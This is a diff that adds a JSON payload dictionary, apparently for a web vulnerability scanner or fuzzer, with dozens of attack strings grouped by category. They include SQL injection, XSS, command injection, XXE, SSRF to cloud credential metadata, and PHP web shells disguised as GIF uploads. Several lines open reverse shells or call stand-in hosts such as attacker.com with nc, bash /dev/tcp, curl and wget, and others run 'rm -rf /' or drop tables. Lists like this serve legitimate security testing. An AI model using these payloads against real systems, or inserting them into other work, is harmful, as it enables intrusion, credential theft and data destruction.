@@ -1,0 +1,302 @@
+{
+  "sql_injection": [
+    "' OR 1=1--",
+    "' OR '1'='1'--",
+    "\" OR \"1\"=\"1\"--",
+    "' OR 1=1#",
+    "' OR 1=1/*",
+    "'; DROP TABLE users;--",
+    "' UNION SELECT NULL, NULL--",
+    "' OR SLEEP(5)--",
+    "' OR 'a'='a",
+    "admin' --",
+    "' OR 1=1 LIMIT 1--",
+    "' OR '1'='1' /*",
+    "' OR 1=1#--",
+    "' OR 1=1;--",
+    "' OR 1=1#",
+    "' OR 1=1-- -",
+    "' OR 1=1--+",
+    "' OR 1=1--#",
+    "' OR 1=1--/*",
+    "' OR 1=1--'",
+    "' OR 1=1--\"",
+    "'; EXEC xp_cmdshell('ping attacker.com')--",
+    "'; WAITFOR DELAY '0:0:5'--",
+    "' OR BENCHMARK(1000000,MD5(1))--"
+  ],
+  "xss": [
+    "<script>alert(1)</script>",
+    "\"><script>alert(1)</script>",
+    "<img src=x onerror=alert(1)>",
+    "<svg/onload=alert(1)>",
+    "<body onload=alert(1)>",
+    "<iframe src='javascript:alert(1)'></iframe>",
+    "<math><mtext></mtext><script>alert(1)</script></math>",
+    "<input onfocus=alert(1) autofocus>",
+    "<a href='javascript:alert(1)'>Click</a>",
+    "<details open ontoggle=alert(1)>",
+    "<script>confirm('XSS')</script>",
+    "<img src=x onerror=confirm('XSS')>",
+    "<svg/onload=confirm('XSS')>",
+    "<body onload=confirm('XSS')>",
+    "<iframe src='javascript:confirm(1)'></iframe>",
+    "<script>prompt('XSS')</script>",
+    "<img src=x onerror=prompt('XSS')>",
+    "<svg/onload=prompt('XSS')>"
+  ],
+  "command_injection": [
+    "; ls -la",
+    "&& whoami",
+    "| id",
+    "`id`",
+    "|| ping -c 1 127.0.0.1",
+    "& cat /etc/passwd",
+    "| net user",
+    "&& dir",
+    "; sleep 5",
+    "| powershell -c calc",
+    "; uname -a",
+    "&& curl http://attacker.com",
+    "| wget http://attacker.com",
+    "; nc -e /bin/sh attacker.com 4444",
+    "&& bash -i >& /dev/tcp/attacker.com/4444 0>&1",
+    "; rm -rf /",
+    "; shutdown -h now"
+  ],
+  "lfi": [
+    "../etc/passwd",
+    "../../etc/passwd",
+    "../../../etc/passwd",
+    "../../../../etc/passwd",
+    "..\\..\\windows\\win.ini",
+    "/etc/passwd%00",
+    "../boot.ini",
+    "../../boot.ini",
+    "../../../../boot.ini",
+    "..\\..\\..\\..\\windows\\win.ini",
+    "../../../../../../etc/shadow",
+    "../../../../../../etc/passwd",
+    "../../../../../../windows/win.ini",
+    "/proc/self/environ",
+    "/etc/hosts",
+    "/var/log/auth.log"
+  ],
+  "rfi": [
+    "http://evil.com/shell.txt",
+    "//evil.com/shell.txt",
+    "https://attacker.com/malicious.php",
+    "ftp://evil.com/file.txt",
+    "file:///etc/passwd",
+    "http://malicious.com/malware.php",
+    "https://badsite.com/shell.php",
+    "http://attacker.com/evil.txt"
+  ],
+  "ssrf": [
+    "http://127.0.0.1:80",
+    "http://localhost:8080",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://[::1]:80/",
+    "file:///etc/passwd",
+    "http://internal-service",
+    "http://0.0.0.0:80",
+    "http://169.254.169.254/latest/user-data/",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/admin"
+  ],
+  "jwt_exposure": [
+    "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c",
+    "eyJhbGciOiJub25lIn0.eyJ1c2VyIjoiYWRtaW4ifQ.",
+    "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJleHAiOjE2MTYyMzkwMjJ9.abc123"
+  ],
+  "api_key": [
+    "AIzaSyA-EXAMPLEKEY1234567890abcdefg",
+    "sk_test_4eC39HqLyjWDarjtT1zdp7dc",
+    "AKIAIOSFODNN7EXAMPLE",
+    "ghp_examplegithubtoken1234567890",
+    "xoxb-1234567890-abcdefghijklmnopqrstuvwx",
+    "SG.xxxxxxx.yyyyyyy",
+    "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9"
+  ],
+  "cors_misconfig": [
+    "Origin: http://evil.com",
+    "Origin: https://attacker.com",
+    "Access-Control-Allow-Origin: *",
+    "Access-Control-Allow-Credentials: true",
+    "Access-Control-Allow-Methods: GET, POST, OPTIONS"
+  ],
+  "open_redirect": [
+    "https://evil.com",
+    "//evil.com",
+    "/\\evil.com",
+    "///evil.com",
+    "http://attacker.com",
+    "http://malicious.com",
+    "https://phishing.com",
+    "http://redirect.com?url=http://evil.com"
+  ],
+  "path_traversal": [
+    "../",
+    "..\\",
+    "../../etc/passwd",
+    "..\\..\\windows\\win.ini",
+    "../../../../../../etc/shadow",
+    "..%2f..%2f..%2f..%2fetc%2fpasswd",
+    "..%5c..%5cwindows%5cwin.ini",
+    "..%252f..%252f..%252f..%252fetc%252fpasswd"
+  ],
+  "file_upload": [
+    "<?php system($_GET['cmd']); ?>",
+    "<script>alert('XSS')</script>",
+    "GIF89a; <?php echo shell_exec($_GET['cmd']); ?>",
+    "<?php echo shell_exec($_GET['cmd']); ?>",
+    "GIF89a; <?php system($_GET['cmd']); ?>"
+  ],
+  "xxe": [
+    "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;</root>",
+    "<!DOCTYPE foo [ <!ELEMENT foo ANY > <!ENTITY xxe SYSTEM \"file:///etc/hosts\" >]><foo>&xxe;</foo>",
+    "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"ftp://attacker.com/file\">]><foo>&xxe;</foo>",
+    "<!DOCTYPE foo [<!ENTITY % xxe SYSTEM \"http://evil.com/evil.dtd\"> %xxe;]>"
+  ],
+  "sqli_time_based": [
+    "' OR IF(1=1,SLEEP(5),0)--",
+    "\" OR IF(1=1,SLEEP(5),0)--",
+    "'; WAITFOR DELAY '0:0:5'--",
+    "' OR SLEEP(10)--",
+    "' OR BENCHMARK(1000000,MD5(1))--"
+  ],
+  "csrf": [
+    "<form action='http://victim.com/change' method='POST'><input name='password' value='hacked'></form>",
+    "<img src='http://victim.com/logout'>",
+    "<script>fetch('http://victim.com/change', {method:'POST', body:'password=hacked'})</script>"
+  ],
+  "host_header_attack": [
+    "Host: evil.com",
+    "X-Forwarded-Host: evil.com",
+    "X-Host: evil.com"
+  ],
+  "user_agent_attack": [
+    "User-Agent: <script>alert(1)</script>",
+    "User-Agent: ../../../../etc/passwd",
+    "User-Agent: () { :; }; echo; /bin/bash -c 'nc attacker.com 4444 -e /bin/bash'",
+    "User-Agent: curl/7.64.1"
+  ],
+  "http_request_smuggling": [
+    "GET / HTTP/1.1\\r\\nHost: victim.com\\r\\nContent-Length: 6\\r\\n\\r\\nG",
+    "POST / HTTP/1.1\\r\\nHost: victim.com\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\n",
+    "GET / HTTP/1.1\\r\\nHost: victim.com\\r\\nTransfer-Encoding: chunked\\r\\n\\r\\n0\\r\\n\\r\\n"
+  ],
+  "xxs_dom": [
+    "javascript:alert(1)",
+    "#<img src=x onerror=alert(1)>",
+    "#<svg/onload=alert(1)>"
+  ],
+  "host_header_injection": [
+    "Host: evil.com",
+    "X-Forwarded-Host: evil.com"
+  ],
+  "csrf_token_leak": [
+    "csrf_token=1234567890abcdef",
+    "csrfmiddlewaretoken=abcdef1234567890"
+  ],
+  "websocket_attack": [
+    "{\"type\":\"subscribe\",\"channel\":\"admin\"}",
+    "{\"action\":\"delete\",\"user\":\"admin\"}"
+  ],
+  "jsonp_callback": [
+    "callback=alert",
+    "cb=alert",
+    "jsonp=alert"
+  ],
+  "template_injection": [
+    "{{7*7}}",
+    "{% print(7*7) %}",
+    "<%= 7*7 %>"
+  ],
+  "prototype_pollution": [
+    "{\"__proto__\":{\"polluted\":\"yes\"}}",
+    "foo=bar&__proto__[polluted]=yes"
+  ],
+  "ssjs_injection": [
+    "'); process.exit(); //",
+    "'); require('child_process').exec('ls'); //"
+  ],
+  "sqli_blind": [
+    "' AND 1=1--",
+    "' AND 1=2--",
+    "' OR 1=1#",
+    "' OR 1=2#"
+  ],
+  "jwt_none_alg": [
+    "eyJhbGciOiJub25lIn0.eyJ1c2VyIjoiYWRtaW4ifQ."
+  ],
+  "bypass_403": [
+    "/admin%2e",
+    "/admin/.",
+    "/admin..;/",
+    "/admin;/",
+    "/admin%20/"
+  ],
+  "ssrf_dns": [
+    "http://attacker.com",
+    "http://127.0.0.1:80",
+    "http://169.254.169.254/latest/meta-data/",
+    "http://localhost:8080",
+    "http://internal"
+  ],
+  "xxe_ftp": [
+    "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"ftp://attacker.com/file\">]><foo>&xxe;</foo>"
+  ],
+  "sqli_out_of_band": [
+    "'; EXEC xp_cmdshell('ping attacker.com')--",
+    "'; SELECT pg_sleep(10)--",
+    "'; LOAD_FILE('/etc/passwd')--"
+  ],
+  "webdav": [
+    "PROPFIND / HTTP/1.1",
+    "SEARCH / HTTP/1.1"
+  ],
+  "csp_bypass": [
+    "<meta http-equiv=\"Content-Security-Policy\" content=\"default-src * 'unsafe-inline' 'unsafe-eval' data: blob:;\">",
+    "<script src='data:text/javascript,alert(1)'></script>"
+  ],
+  "nosql_injection": [
+    "{ \"$ne\": null }",
+    "{ \"$gt\": \"\" }",
+    "{ \"$regex\": \".*\" }",
+    "{ \"$where\": \"this.password.length > 0\" }",
+    "{ \"$gt\": 0 }",
+    "{ \"$in\": [\"admin\", \"user\"] }",
+    "{ \"$nin\": [\"guest\"] }",
+    "{ \"$or\": [{ \"username\": \"admin\" }, { \"username\": \"root\" }] }"
+  ],
+  "xml_injection": [
+    "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
+    "<foo><bar>test</bar></foo>",
+    "<foo><bar>&xxe;</bar></foo>",
+    "<foo><![CDATA[<script>alert(1)</script>]]></foo>"
+  ],
+  "ldap_injection": [
+    "*)(&)",
+    "admin)(|",
+    "admin*)",
+    "*)(&(objectclass=*))",
+    "admin)(objectclass=*)"
+  ],
+  "buffer_overflow": [
+    "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+    "BBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBB",
+    "CCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCCC",
+    "DDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDDD"
+  ],
+  "format_string": [
+    "%x%x%x%x",
+    "%s%s%s%s",
+    "%n%n%n%n",
+    "%p%p%p%p"
+  ],
+  "clickjacking": [
+    "<iframe src='http://evil.com' style='opacity:0;'></iframe>",
+    "<iframe src='http://evil.com' style='width:100%;height:100%;position:absolute;top:0;left:0;opacity:0;'></iframe>"
+  ]
+}
